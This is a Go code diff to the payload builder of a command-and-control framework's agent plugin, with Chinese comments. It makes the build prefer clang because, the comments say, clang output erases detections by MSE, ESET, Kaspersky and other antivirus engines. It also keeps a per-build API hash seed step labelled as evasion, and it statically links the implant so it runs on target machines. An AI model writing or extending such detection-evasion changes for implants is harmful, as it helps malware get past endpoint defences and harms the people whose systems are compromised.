@@ -11,6 +11,7 @@ import (
 	"math/rand/v2"
 	"net"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"sort"
 	"strconv"
@@ -554,11 +555,34 @@ func (p *PluginAgent) GenerateProfiles(profile adaptix.BuildProfile) ([][]byte, 
 	return agentProfiles, nil
 }
 
+/*
+clangCompilerFor 返回可用的 clang 编译器名（找不到返回空串）。
+
+	探测顺序：arch 专用前缀 clang++ → 通用 clang++。
+	只做 PATH 上"是否存在"的判断（exec.LookPath），不执行。
+*/
+func clangCompilerFor(arch string) string {
+	cands := []string{}
+	if arch == "x86" {
+		cands = append(cands, "i686-w64-mingw32-clang++")
+	} else {
+		cands = append(cands, "x86_64-w64-mingw32-clang++")
+	}
+	cands = append(cands, "clang++")
+	for _, c := range cands {
+		if _, err := exec.LookPath(c); err == nil {
+			return c
+		}
+	}
+	return ""
+}
 func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [][]byte) ([]byte, string, error) {
 	var (
 		Filename string
 		Payload  []byte
 	)
+
+	useClang := false
 
 	/// START CODE HERE
 
@@ -635,6 +659,16 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 		Filename = "agent.x64"
 	}
 
+	/* 编译器选择：沙盒实测表明 clang 产物的代码骨架与 GCC 完全不同，
+	   MSE / ESET / 卡巴 / IKARUS / GDATA / OneStatic 的家族检出会一起消失。
+	   所以构建机上只要有 clang++ 就优先用 clang，否则回落到 mingw g++（行为不变）。 */
+	if cand := clangCompilerFor(generateConfig.Arch); cand != "" {
+		Compiler = cand
+		useClang = true
+	}
+	_ = Ts.TsAgentBuildLog(profile.BuilderId, adaptix.BUILD_LOG_INFO,
+		fmt.Sprintf("Compiler: %s (clang=%v)", Compiler, useClang))
+
 	svcName := ""
 	for _, char := range generateConfig.SvcName {
 		svcName += fmt.Sprintf("\\x%02x", char)
@@ -656,14 +690,14 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 	}
 
 	if generateConfig.Format == "Service Exe" {
-			// 每构建换 API 哈希种子（MSE-EVASION 的"每构建唯一化"）：
-	// 重新生成 ApiDefines.h，其 #define DJB2_SEED / STR_XOR_KEY 会被
-	// ProcLoader / ApiLoader / Syscalls 自动采用，agent 与生成器不再共享同一套固定哈希。
-	buildSeed := 1000 + time.Now().UnixNano()%63000
-	_ = Ts.TsAgentBuildLog(profile.BuilderId, adaptix.BUILD_LOG_INFO, fmt.Sprintf("API hash seed: %d", buildSeed))
-	_ = Ts.TsAgentBuildExecute(profile.BuilderId, currentDir, "sh", "-c",
-		fmt.Sprintf("python3 %s/files/hashes.py --seed %d > %s/ApiDefines.h", ObjectDir, buildSeed, ObjectDir))
-cmdConfig = fmt.Sprintf("%s %s %s/config.cpp -DBUILD_SVC -DSERVICE_NAME='\"%s\"' -DPROFILE='\"%s\"' -DPROFILE_SIZE=%d -o %s/config.o", Compiler, cFlags, ObjectDir, svcName, string(agentProfile), agentProfileSize, tempDir)
+		// 每构建换 API 哈希种子（MSE-EVASION 的"每构建唯一化"）：
+		// 重新生成 ApiDefines.h，其 #define DJB2_SEED / STR_XOR_KEY 会被
+		// ProcLoader / ApiLoader / Syscalls 自动采用，agent 与生成器不再共享同一套固定哈希。
+		buildSeed := 1000 + time.Now().UnixNano()%63000
+		_ = Ts.TsAgentBuildLog(profile.BuilderId, adaptix.BUILD_LOG_INFO, fmt.Sprintf("API hash seed: %d", buildSeed))
+		_ = Ts.TsAgentBuildExecute(profile.BuilderId, currentDir, "sh", "-c",
+			fmt.Sprintf("python3 %s/files/hashes.py --seed %d > %s/ApiDefines.h", ObjectDir, buildSeed, ObjectDir))
+		cmdConfig = fmt.Sprintf("%s %s %s/config.cpp -DBUILD_SVC -DSERVICE_NAME='\"%s\"' -DPROFILE='\"%s\"' -DPROFILE_SIZE=%d -o %s/config.o", Compiler, cFlags, ObjectDir, svcName, string(agentProfile), agentProfileSize, tempDir)
 	} else {
 		cmdConfig = fmt.Sprintf("%s %s %s/config.cpp -DPROFILE='\"%s\"' -DPROFILE_SIZE=%d -o %s/config.o", Compiler, cFlags, ObjectDir, string(agentProfile), agentProfileSize, tempDir)
 	}
@@ -693,6 +727,11 @@ cmdConfig = fmt.Sprintf("%s %s %s/config.cpp -DBUILD_SVC -DSERVICE_NAME='\"%s\"'
 		Filename += ".exe"
 		if generateConfig.IatHiding {
 			if generateConfig.Arch == "x86" {
+				if useClang {
+					/* clang64 的 libc++/libunwind/winpthread 必须静态链，否则目标机报 STATUS_DLL_NOT_FOUND
+					   （本地实测踩到 0xC0000135）；同时关掉 -masm 差异带来的告警。 */
+					lFlags += " -static -static-libstdc++"
+				}
 				lFlags += " -Wl,-e,_WinMain@16"
 			} else {
 				lFlags += " -Wl,-e,WinMain"
